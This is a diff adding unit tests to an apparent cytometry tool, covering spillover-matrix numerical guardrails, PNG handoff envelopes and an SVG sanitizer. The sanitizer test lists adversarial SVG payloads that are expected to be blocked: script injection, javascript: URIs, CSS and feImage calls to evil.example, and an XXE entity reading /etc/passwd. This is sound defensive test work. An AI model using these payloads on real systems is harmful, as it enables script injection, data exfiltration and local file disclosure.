@@ -12,6 +12,7 @@ import {
   exportOsiPopulationHandoffV2,
   exportOsiSvgPanelHandoffV2,
   isSpilloverInvertible,
+  matrixConditionNumber,
   OSI_DESIGN_V1_SCHEMA,
   OSI_HANDOFF_V2_SCHEMA,
   OSI_PANEL_SVG_RASTER_V1_CONTRACT,
@@ -375,6 +376,59 @@ describe('Loop 1: Spillover matrix numerical guardrails', () => {
     const roundtripped = parseWorkspaceJson(serializeWorkspaceJson(ws));
     expect(roundtripped.compensationMatrices[0].qcStatus).toBe('warn');
     expect(roundtripped.compensationMatrices[0].qcWarnings?.length).toBeGreaterThan(0);
+  });
+
+  it('handles extreme IEEE-754 Float64 matrix scales (1e160 and 1e-170) without overflow/underflow and fails closed on NaN/invalid threshold options', () => {
+    expect(matrixConditionNumber([[1e160, 0], [0, 1e160]])).toBeCloseTo(1, 12);
+    expect(matrixConditionNumber([[1e-170, 0], [0, 1e-170]])).toBeCloseTo(1, 12);
+
+    const hugeComp = buildCompensationMatrix({
+      channels: ['A', 'B'],
+      matrix: [
+        [1e160, 0],
+        [0, 1e160],
+      ],
+    });
+    expect(hugeComp.conditionNumber).toBeCloseTo(1, 12);
+    expect(hugeComp.scaledDeterminant).toBeCloseTo(1, 12);
+    // Workspace Zod roundtrip succeeds even when raw determinant exceeded 1.8e308
+    const ws = createEmptyWorkspace('Extreme Scale');
+    ws.compensationMatrices.push(hugeComp);
+    expect(() => parseWorkspaceJson(serializeWorkspaceJson(ws))).not.toThrow();
+
+    const tinyReport = validateSpilloverMatrix({
+      channels: ['A', 'B'],
+      matrix: [
+        [1e-170, 0],
+        [0, 1e-170],
+      ],
+    });
+    expect(tinyReport.valid).toBe(true);
+    expect(tinyReport.conditionNumber).toBeCloseTo(1, 12);
+
+    // Passing NaN / Infinity / < 1 for maxConditionNumber or warnConditionNumber must NEVER bypass refusal!
+    const illMat = {
+      channels: ['A', 'B'],
+      matrix: [
+        [1, 1 - 1e-12],
+        [1, 1],
+      ],
+    };
+    for (const badOpt of [
+      { maxConditionNumber: Number.NaN },
+      { maxConditionNumber: Number.POSITIVE_INFINITY },
+      { maxConditionNumber: 0.5 },
+      { warnConditionNumber: Number.NaN },
+      { warnConditionNumber: -10 },
+    ]) {
+      const rep = validateSpilloverMatrix(illMat, badOpt);
+      expect(rep.valid).toBe(false);
+      expect(rep.qcStatus).toBe('fail');
+      expect(rep.code).toBe('SPILLOVER_ILL_CONDITIONED');
+      expect(() => buildCompensationMatrix(illMat, 'bad_opt', 'Bad Opt', badOpt)).toThrowError(
+        SpilloverMatrixError,
+      );
+    }
   });
 });
 
@@ -774,5 +828,96 @@ describe('Loop 1: osi-handoff-v2 gated-population summary table & SVG panel expo
 
     // Empty population summary refused
     expect(() => buildOsiPopulationSummaryTable({ samples: [] })).toThrowError(OsiHandoffError);
+  });
+
+  it('blocks all 7 adversarial SVG firewall bypasses, supports binary osi.panel.png/1 payloads, and keeps compensationQc.applied=false on uncompensated datasets', () => {
+    const adversarialSvgs = [
+      // 1. Namespace-prefixed <svg:script>
+      '<svg:svg xmlns:svg="http://www.w3.org/2000/svg"><svg:script>alert(1)</svg:script></svg:svg>',
+      // 2. Namespace-prefixed <svg:image> sneaking under osi.panel.svg/1
+      '<svg:svg xmlns:svg="http://www.w3.org/2000/svg"><svg:image href="data:image/png;base64,AAA"/></svg:svg>',
+      '<svg:svg xmlns:svg="http://www.w3.org/2000/svg"><svg:image href="data:image/png;base64,AAAA"/></svg:svg>',
+      // 3. CSS @import and external url(...) exfiltration
+      '<svg xmlns="http://www.w3.org/2000/svg"><style>@import url("https://evil.example/x.css");</style></svg>',
+      '<svg xmlns="http://www.w3.org/2000/svg"><rect width="10" height="10" style="fill: url(https://evil.example/p)"/></svg>',
+      // 4. Entity-encoded javascript: URI
+      '<svg xmlns="http://www.w3.org/2000/svg"><use href="&#x6a;avascript:alert(1)"/></svg>',
+      // 5. Protocol-relative // URI
+      '<svg xmlns="http://www.w3.org/2000/svg"><use href="//evil.example/p"/></svg>',
+      // 6. <!DOCTYPE / <!ENTITY XXE declaration
+      '<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><svg xmlns="http://www.w3.org/2000/svg"><text>&xxe;</text></svg>',
+      // 7. SMIL & external filter mutation tags (<set>, <animate>, <animateTransform>, <animateMotion>, <feImage>)
+      '<svg xmlns="http://www.w3.org/2000/svg"><rect id="r" width="10" height="10"><set attributeName="onload" to="alert(1)"/></rect></svg>',
+      '<svg xmlns="http://www.w3.org/2000/svg"><rect width="10" height="10"><animate attributeName="x" from="0" to="10"/></rect></svg>',
+      '<svg xmlns="http://www.w3.org/2000/svg"><g><animateTransform attributeName="transform" type="scale" from="1" to="2"/></g></svg>',
+      '<svg xmlns="http://www.w3.org/2000/svg"><path d="M0 0 L10 10"><animateMotion path="M0 0 L5 5"/></path></svg>',
+      '<svg xmlns="http://www.w3.org/2000/svg"><filter id="f"><feImage href="https://evil.example/x.png"/></filter></svg>',
+    ];
+
+    for (const badSvg of adversarialSvgs) {
+      expect(() =>
+        exportOsiSvgPanelHandoffV2({
+          svg: badSvg,
+          payloadContract: OSI_PANEL_SVG_V1_CONTRACT,
+        }),
+      ).toThrowError(OsiHandoffError);
+    }
+
+    // Binary osi.panel.png/1 payload with non-UTF-8 bytes (0x89 PNG signature + arbitrary binary bytes)
+    const pngBytes = new Uint8Array([
+      0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0x00, 0xff, 0xfe, 0xfd, 0x80, 0x99,
+    ]);
+    const pngEnv = buildOsiHandoffV2Envelope({
+      toApp: 'figsmith',
+      payloadContract: 'osi.panel.png/1',
+      mimeType: 'image/png',
+      fileName: 'panel.png',
+      label: 'Cytometry Raster Panel',
+      payload: pngBytes,
+      rawInputSha256s: ['c'.repeat(64)],
+    });
+    expect(pngEnv.payloadText).toBe('');
+    expect(pngEnv.envelope.sizeBytes).toBe(pngBytes.byteLength);
+    expect(pngEnv.envelope.rawSha256).toBe(sha256Hex(pngBytes));
+    validateOsiHandoffV2Envelope(pngEnv.envelope, pngBytes);
+
+    // Uncompensated dataset in a workspace that happens to hold an unused CompensationMatrix MUST report compensationQc.applied === false
+    const rawUncomp = makeSimpleDataset(
+      ['FSC-A', 'FITC-A'],
+      [new Float32Array([50000, 80000]), new Float32Array([1000, 9000])],
+      'RawUncompensated.fcs',
+    );
+    const ws = createEmptyWorkspace('Unapplied Matrix Check');
+    ws.gates.push({
+      id: 'pos',
+      name: 'FITC+',
+      parentId: null,
+      type: 'range',
+      xChannel: 'FITC-A',
+      min: 0.2,
+      max: 1.0,
+      coordinateSpace: 'display',
+    });
+    ws.compensationMatrices.push(
+      buildCompensationMatrix({
+        channels: ['FITC-A', 'PE-A'],
+        matrix: [
+          [1, 0.2],
+          [0.05, 1],
+        ],
+      }),
+    );
+    const statsOut = executeCytoTool(
+      'stats',
+      { sampleId: 'RawUncompensated.fcs', format: 'osi-handoff-v2' },
+      {
+        datasets: new Map([['RawUncompensated.fcs', rawUncomp]]),
+        activeSampleId: 'RawUncompensated.fcs',
+        workspace: ws,
+      },
+    ) as { table: { compensationQc: { applied: boolean; conditionNumber: number | null; qcStatus: string | null } } };
+    expect(statsOut.table.compensationQc.applied).toBe(false);
+    expect(statsOut.table.compensationQc.conditionNumber).toBeNull();
+    expect(statsOut.table.compensationQc.qcStatus).toBeNull();
   });
 });
